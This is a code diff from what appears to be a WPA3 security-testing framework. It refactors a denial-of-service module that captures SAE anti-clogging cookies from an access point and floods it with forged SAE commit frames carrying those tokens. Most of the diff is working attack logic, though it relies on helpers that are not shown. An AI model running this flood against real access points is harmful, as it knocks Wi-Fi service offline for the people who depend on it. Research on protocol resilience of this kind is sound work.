@@ -1,17 +1,15 @@
 #include "attacks/DoS_hard/PMK_gobbler/pmk_gobbler.h"
 #include <chrono>
+#include <memory>
 #include <thread>
-#include <tins/tins.h>
-#include <unistd.h>
 #include <utility>
 #include "attacks/DoS_hard/cookie_guzzler/capture_commit_values.h"
 #include "attacks/DoS_soft/bl0ck/bl0ck.h"
-#include "attacks/mc_mitm/wifi_util.h"
-#include "net_parser/radiotap_defs.h"
 #include "attacks/components/sniffer_helper.h"
 #include "ex_program/external_actors/ExternalConn.h"
 #include "interrupt.h"
 #include "logger/log.h"
+#include "net_parser/radiotap_defs.h"
 #include "observer/resource_checker.h"
 #include "observer/station_counter.h"
 #include "system/firmware/ath9k_htc.h"
@@ -20,22 +18,46 @@ using namespace std;
 using namespace chrono;
 
 namespace wpa3_tester::pmk_gobbler {
+namespace {
+constexpr int PCAP_SNAPSHOT_LEN = 2000;
+constexpr int PCAP_READ_TIMEOUT_MS = 100;
+constexpr int PCAP_PROMISC = 1;
+
+class PcapCapture {
+	using PcapPtr = std::unique_ptr<pcap_t, void (*)(pcap_t *)>;
+	PcapPtr handle_{ nullptr, [](pcap_t *h) { if(h) pcap_close(h); } };
+public:
+	PcapCapture(const string &iface, const string &filter) {
+		char errbuf[PCAP_ERRBUF_SIZE];
+		pcap_t *raw = pcap_open_live(iface.c_str(), PCAP_SNAPSHOT_LEN, PCAP_PROMISC,
+			PCAP_READ_TIMEOUT_MS, errbuf);
+		if(!raw) throw run_err("pcap_open_live failed: {}", string(errbuf));
+		handle_.reset(raw);
+		bpf_program fp{};
+		if(pcap_compile(handle_.get(), &fp, filter.c_str(), 1, PCAP_NETMASK_UNKNOWN) != 0)
+			throw run_err("BPF compile failed ({}): {}", filter, string(pcap_geterr(handle_.get())));
+		const int set_result = pcap_setfilter(handle_.get(), &fp);
+		pcap_freecode(&fp);
+		if(set_result != 0)
+			throw run_err("pcap_setfilter failed: {}", string(pcap_geterr(handle_.get())));
+		if(pcap_setnonblock(handle_.get(), 1, errbuf) != 0)
+			throw run_err("pcap_setnonblock failed: {}", string(errbuf));
+	}
+	[[nodiscard]] pcap_t *get() const { return handle_.get(); }
+};
+}
 optional<ACMCookie> parse_acm_response(const frame_raw_t &frame) {
 	const auto sae = sae_helper::parse_sae_commit(frame);
 	if(!sae || sae->token.empty()) return nullopt;
 	const uint16_t radiotap_len = radiotap::get_rt_len(frame);
-	if(!radiotap_len || frame.size() < radiotap_len + offsetof(dot11::MgmtHdr, addr2)) return nullopt;
+	if(!radiotap_len ||
+		frame.size() < radiotap_len + offsetof(dot11::MgmtHdr, addr1) + MacAddr::len) return nullopt;
 	return ACMCookie{ .sta_mac = MacAddr(frame.data() + radiotap_len + offsetof(dot11::MgmtHdr, addr1)), .token = sae->token };
 }
 void capture_cookies(const string &sniff_iface, const MacAddr &ap_mac, CookieStore &store) {
-	SnifferConfiguration cfg;
-	cfg.set_immediate_mode(true);
-	cfg.set_timeout(100); //TODO hardcoded
-	cfg.set_filter("wlan type mgt subtype auth and wlan addr2 " + ap_mac.to_string());
-	Sniffer sniffer(sniff_iface, cfg);
-	char errbuf[PCAP_ERRBUF_SIZE];
-	pcap_setnonblock(sniffer.get_pcap_handle(), 1, errbuf);
-	components::poll_sniffer<monostate>(sniffer.get_pcap_handle(), nullopt, [&](const frame_raw_t &frame) -> optional<monostate> {
+	const PcapCapture capture(sniff_iface,
+		"wlan type mgt subtype auth and wlan addr2 " + ap_mac.to_string());
+	components::poll_sniffer<monostate>(capture.get(), nullopt, [&](const frame_raw_t &frame) -> optional<monostate> {
 		if(store.stop.load()) return monostate{};
 		if(auto entry = parse_acm_response(frame)) {
 			scoped_lock lock(store.mtx);
@@ -50,11 +72,10 @@ void capture_cookies(const string &sniff_iface, const MacAddr &ap_mac, CookieSto
 pair<ACMCookie, int> trigger_acm(const string &iface, const string &sniff_iface, const string &att_mac,
 	const MacAddr &ap_mac, const int acm_pause_millisec, const int trigger_count,
 	const sae_helper::SAEPair &sae_params, const int burst_size) {
-	auto [fd, addr] = bl0ck_attack::get_unblocking_socket(iface);
-	SnifferConfiguration cfg;
-	cfg.set_immediate_mode(true);
-	cfg.set_filter("wlan type mgt subtype auth");
-	Sniffer sniffer(sniff_iface, cfg);
+	auto sock = bl0ck_attack::get_unblocking_socket(iface);
+	const int fd = sock.fd;
+	const sockaddr_ll &addr = sock.addr;
+	const PcapCapture capture(sniff_iface, "wlan type mgt subtype auth");
 	log(LogLevel::INFO, "Triggering ACM (max {} frames, burst {})...", trigger_count, burst_size);
 	int ap_responses = 0;
 	int any_frames = 0;
@@ -65,7 +86,7 @@ pair<ACMCookie, int> trigger_acm(const string &iface, const string &sniff_iface,
 			sendto(fd, bytes.data(), bytes.size(), MSG_DONTWAIT,
 				reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
 		}
-		auto result = components::poll_sniffer<ACMCookie>(sniffer.get_pcap_handle(),
+		auto result = components::poll_sniffer<ACMCookie>(capture.get(),
 			milliseconds(acm_pause_millisec),
 			[&](const frame_raw_t &res_frame) -> optional<ACMCookie> {
 				if(const auto sae = sae_helper::parse_sae_commit(res_frame)) {
@@ -86,18 +107,18 @@ pair<ACMCookie, int> trigger_acm(const string &iface, const string &sniff_iface,
 				return nullopt;
 			});
 		if(holds_alternative<ACMCookie>(result)) {
-			log(LogLevel::INFO, "ACM confirmed active after {} frames", i + burst_size);
-			close(fd);
-			return { get<ACMCookie>(result), i + burst_size };
+			log(LogLevel::INFO, "ACM confirmed active after {} frames", i + this_burst);
+			return { get<ACMCookie>(result), i + this_burst };
 		}
 	}
-	close(fd);
 	throw run_err("ACM not activated after {} frames", trigger_count);
 }
 void burst_with_cookies(const string &iface, const string &sta_mac, const MacAddr &ap_mac, CookieStore &store,
 	const int attack_time_sec, const sae_helper::SAEPair &sae_params, const size_t burst_size,
 	const size_t frames_per_second_limit, const int /*cookie_wait_ms*/) {
-	auto [fd, addr] = bl0ck_attack::get_unblocking_socket(iface);
+	auto sock = bl0ck_attack::get_unblocking_socket(iface);
+	const int fd = sock.fd;
+	const sockaddr_ll &addr = sock.addr;
 	log(LogLevel::INFO, "Burst phase started, duration: {}s", attack_time_sec);
 	dos_helpers::timed_burst(fd, addr, attack_time_sec, burst_size, frames_per_second_limit, [&]() -> optional<frame_raw_t> {
 		optional<ACMCookie> entry;
@@ -121,7 +142,6 @@ void burst_with_cookies(const string &iface, const string &sta_mac, const MacAdd
 		burst_params.token = entry->token;
 		return optional{ make_sae_commit(ap_mac, entry->sta_mac, burst_params) };
 	});
-	close(fd);
 	store.stop.store(true); // signal capture thread to exit
 }
 void run_attack(RunStatus &rs) {
